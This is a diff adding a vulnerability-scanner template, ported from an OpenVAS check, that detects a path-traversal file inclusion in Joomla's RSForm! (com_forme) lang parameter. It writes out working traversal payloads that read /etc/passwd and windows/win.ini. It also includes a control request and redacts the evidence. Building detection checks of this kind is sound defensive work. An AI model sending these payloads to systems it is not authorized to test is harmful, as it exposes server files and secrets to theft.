@@ -1,0 +1,215 @@
+# Joomla RSForm! (com_forme) lang parameter local file inclusion
+#
+# The RSForm! component for Joomla! (1.0.5) builds a path from the unauthenticated "lang" query parameter of
+# index.php?option=com_forme&func=thankyou without validation, so "../" sequences (and a trailing NUL on old PHP)
+# read any file the web server user can read.
+#
+# Detection (benign, read-only): for the web root and /joomla, fetch index.php and require a Joomla page (the
+# generator meta tag); then GET index.php?option=com_forme&func=thankyou&lang=<15 x ../>etc/passwd%00 and match
+# the CONTENT of /etc/passwd; when the page answers but no passwd line comes back, windows/win.ini. QoD 75
+# (response analysis). Nothing is written.
+#
+# Improvements over the source NASL:
+#   - The NASL matches the file name anywhere in the reply; the feed reads the file content with a strict line
+#     pattern.
+#   - A control request (same parameter, an absent random directory that still ends with the file that hit) must
+#     come back WITHOUT the file, so a blanket responder or a honeypot keying a fake file on the path suffix is
+#     not reported (fail-closed: no control reply -> no finding).
+#   - The account name (unless "root"), password field and gecos of the uid-0 line are redacted before they
+#     reach the finding.
+#
+# No CVE applies, so no cvss. The SQL injection also named in the advisory is not tested here.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_joomla_rsform_44724.nasl (GPL-2.0-only).
+uid: 68cb0ca1-622a-4207-a734-521509834162
+name: "Joomla RSForm! com_forme lang file inclusion"
+description: |
+  Tests the RSForm! component for Joomla! (com_forme) for the unauthenticated file inclusion through the lang
+  query parameter of index.php?option=com_forme&func=thankyou. In the web root and /joomla the feed first requires
+  a Joomla page, then requests the script with lang set to fifteen "../" sequences followed by etc/passwd and,
+  when no passwd content comes back, windows/win.ini. The content of the file in the reply confirms the flaw. A
+  control request for an absent random path through the same parameter must not return the file, so a server that
+  serves the same content on every request is not reported. Only world-readable system files are read. The
+  account name (unless root), password field and gecos of the uid-0 line are redacted from the evidence.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [joomla, rsform, php, file-inclusion, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.rsjoomla.com/joomla-extensions/joomla-form.html"
+  # OpenVAS/Greenbone NASL 2010/gb_joomla_rsform_44724.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/joomla"]
+
+  - id: init-index
+    action: set_var
+    var_name: idx
+    var_value: {status: 0, body: ""}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-path
+    action: set_var
+    var_name: ctrl_path
+    var_value: ""
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: index-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: idx
+
+  - id: joomla-gate
+    action: script
+    store_as: joomla
+    code: |
+      type_of(idx.body) == "string" && idx.status == 200 && idx.body.to_lower().contains("joomla")
+
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_forme&func=thankyou&lang=../../../../../../../../../../../../../../../etc/passwd%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "joomla == true"
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        let name = passwd_m.captures[0];
+        name.trim();
+        if name == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_forme&func=thankyou&lang=../../../../../../../../../../../../../../../windows/win.ini%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  # Control: absent random directory, but the path still ENDS with the file that hit.
+  - id: control-path
+    action: script
+    code: |
+      let f = if lin_proof != "" { "etc/passwd" } else { win_file };
+      "noctis-absent-" + oob_token + "/" + f
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_path
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_forme&func=thankyou&lang=../../../../../../../../../../../../../../../{{ctrl_path}}%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Joomla RSForm! com_forme lang file inclusion"
+        description: "An unauthenticated GET to the Joomla RSForm! com_forme component with the lang parameter set to /etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw discloses any other file the web server user can read, such as configuration.php."
+        remediation: "Update or remove the RSForm! (com_forme) component, or make it validate the lang parameter against a list of installed languages."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET {{dir}}/index.php?option=com_forme&func=thankyou&lang=../../../../../../../../../../../../../../../etc/passwd%00 returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-windows
+    action: match
+    source: win_file
+    pattern: "^windows/win\\.ini$"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Joomla RSForm! com_forme lang file inclusion"
+        description: "An unauthenticated GET to the Joomla RSForm! com_forme component with the lang parameter set to /windows/win.ini returned that file's content, while the same request for an absent file did not. The same flaw discloses any other file the web server user can read, such as configuration.php."
+        remediation: "Update or remove the RSForm! (com_forme) component, or make it validate the lang parameter against a list of installed languages."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET {{dir}}/index.php?option=com_forme&func=thankyou&lang=../../../../../../../../../../../../../../../windows/win.ini%00 returned the content of windows/win.ini; control for an absent file returned no file content"
+      stop: true
